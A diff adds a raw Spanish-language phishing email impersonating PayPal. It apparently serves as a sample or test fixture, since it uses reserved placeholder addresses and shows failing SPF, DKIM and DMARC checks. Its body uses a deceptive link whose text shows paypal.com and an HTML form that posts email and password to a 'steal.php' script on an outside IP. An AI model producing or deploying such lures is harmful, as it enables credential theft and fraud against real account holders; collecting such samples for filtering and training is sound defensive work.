@@ -1,0 +1,28 @@
+Return-Path: <bounce@mailer-random.top>
+Received: from mx.mailer-random.top (mailer-random.top [198.51.100.23])
+	by mx.example.com (Postfix) with ESMTPS id 4F2A1B
+	for <cliente@example.com>; Mon, 21 Dec 2026 09:14:03 +0100
+Authentication-Results: mx.example.com; spf=fail smtp.mailfrom=mailer-random.top;
+	dkim=fail header.d=paypal-verificacion.xyz; dmarc=fail header.from=paypal-verificacion.xyz
+From: "PayPal Servicio al Cliente" <security@paypal-verificacion.xyz>
+Reply-To: soporte@mailer-random.top
+To: cliente@example.com
+Subject: URGENTE: Su cuenta ha sido suspendida - Verifique ahora
+Date: Mon, 21 Dec 2026 09:13:58 +0100
+MIME-Version: 1.0
+Content-Type: text/html; charset="utf-8"
+
+<html><body>
+<h2>Estimado cliente:</h2>
+<p>Hemos detectado actividad sospechosa y su cuenta ha sido <b>suspendida</b>.
+Para restaurarla debe <b>verificar</b> sus datos en las próximas 24 horas.</p>
+<p>Haga clic aquí para confirmar su identidad:</p>
+<a href="http://192.0.2.15/login/paypal">https://www.paypal.com/login</a>
+<form action="http://192.0.2.15/steal.php" method="post">
+  <input type="text" name="email" placeholder="Correo">
+  <input type="password" name="password" placeholder="Contraseña">
+  <button>Iniciar sesión</button>
+</form>
+<p>Si no completa la verificación, su cuenta será bloqueada.</p>
+<p>Atentamente, el equipo de seguridad de PayPal.</p>
+</body></html>
